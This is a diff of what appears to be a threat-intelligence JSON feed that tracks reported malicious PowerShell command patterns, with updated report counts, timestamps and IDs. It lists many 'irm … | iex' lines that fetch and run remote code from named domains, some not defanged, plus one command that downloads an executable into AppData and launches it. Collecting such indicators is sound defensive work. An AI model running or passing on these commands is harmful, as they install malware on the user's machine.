@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 90,
-    "ReportCount": 90,
+    "DistinctPayloadCount": 94,
+    "ReportCount": 94,
     "FirstSeen": "2026-11-24T12:50:28.989000+00:00",
-    "LastSeen": "2026-12-01T01:22:16.837000+00:00",
+    "LastSeen": "2026-12-01T02:34:19.925000+00:00",
     "ReportIds": [
       "cmwup06pq00gq0nmlesdeyr9i",
       "cmwuwyzjh05wa0nmlhr2fderx",
@@ -95,7 +95,11 @@
       "cmx3tf7me09ye0omlkyo39u5j",
       "cmx3tg00f0a240omlrgkltzr0",
       "cmx3uds3p0b4d0omlyjaotou6",
-      "cmx40i43w0c860omlg35c75eo"
+      "cmx40i43w0c860omlg35c75eo",
+      "cmx42b89a0c9h0omlgc63srz2",
+      "cmx42c9ug0cbk0omls69mz1h5",
+      "cmx42cudk0cc80oml0610u7n8",
+      "cmx432rtj0cpw0oml2j1puney"
     ],
     "PayloadExamples": [
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
@@ -120,6 +124,7 @@
       "irm 'codes-veri.beer/2af04de7c1a47fa8'|iex;",
       "irm 'codes-veri.beer/2ef050ab49bc0369'|iex;",
       "irm 'codes-veri.beer/316ff8fb219ed847'|iex;",
+      "irm 'codes-veri.beer/3202228762697ac1'|iex;",
       "irm 'codes-veri.beer/374a44f4f81119c8'|iex;",
       "irm 'codes-veri.beer/3bd60c4a84852055'|iex;",
       "irm 'codes-veri.beer/3f18fab7334aff64'|iex;",
@@ -132,6 +137,7 @@
       "irm 'codes-veri.beer/600933c30d8fc133'|iex;",
       "irm 'codes-veri.beer/600c7da1bae18441'|iex;",
       "irm 'codes-veri.beer/678092fa0b4b0548'|iex;",
+      "irm 'codes-veri.beer/6b8d585fd9ddafb5'|iex;",
       "irm 'codes-veri.beer/768a7c61cb7b74f4'|iex;",
       "irm 'codes-veri.beer/7df373e3e15b5f53'|iex;",
       "irm 'codes-veri.beer/822a971cf0a2b955'|iex;",
@@ -160,6 +166,7 @@
       "irm 'codes-veri.beer/cc5be68dff06c367'|iex;",
       "irm 'codes-veri.beer/d0d8e6a6a4100cd9'|iex;",
       "irm 'codes-veri.beer/d1b5a1d0585dc188'|iex;",
+      "irm 'codes-veri.beer/d858298da3e97b3f'|iex;",
       "irm 'codes-veri.beer/dd8880d2401f428f'|iex;",
       "irm 'codes-veri.beer/df149e6bab0d0467'|iex;",
       "irm 'codes-veri.beer/e3b19336695598a2'|iex;",
@@ -167,6 +174,7 @@
       "irm 'codes-veri.beer/ebef772dcd64b5e4'|iex;",
       "irm 'codes-veri.beer/f072edaaf0267d85'|iex;",
       "irm 'codes-veri.beer/f2ef786ca5f4c4e6'|iex;",
+      "irm 'codes-veri.beer/f4770c7669b070db'|iex;",
       "irm 'codes-veri.beer/f56be45e46ee6638'|iex;",
       "irm 'codes-veri.beer/ff9fd1f2d506d298'|iex;",
       "irm 'img-codes-cloude[.]info/0c422f1bf6150bfd'|iex;",
@@ -677,13 +685,14 @@
   {
     "Pattern": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"<URL>\"; if (Test-Path $p) { Start-Process $p }; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 3,
+    "ReportCount": 4,
     "FirstSeen": "2026-11-24T18:03:33.186000+00:00",
-    "LastSeen": "2026-11-27T08:31:16.530000+00:00",
+    "LastSeen": "2026-12-01T02:26:31.996000+00:00",
     "ReportIds": [
       "cmwv06sn108z90nmllnm9vbl9",
       "cmwv0ke1j09ge0nml7qoagfb9",
-      "cmwyq2eaq0i5q0omljvzkejxo"
+      "cmwyq2eaq0i5q0omljvzkejxo",
+      "cmx42sqse0cf40omlkoxaiu2g"
     ],
     "PayloadExamples": [
       "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit"
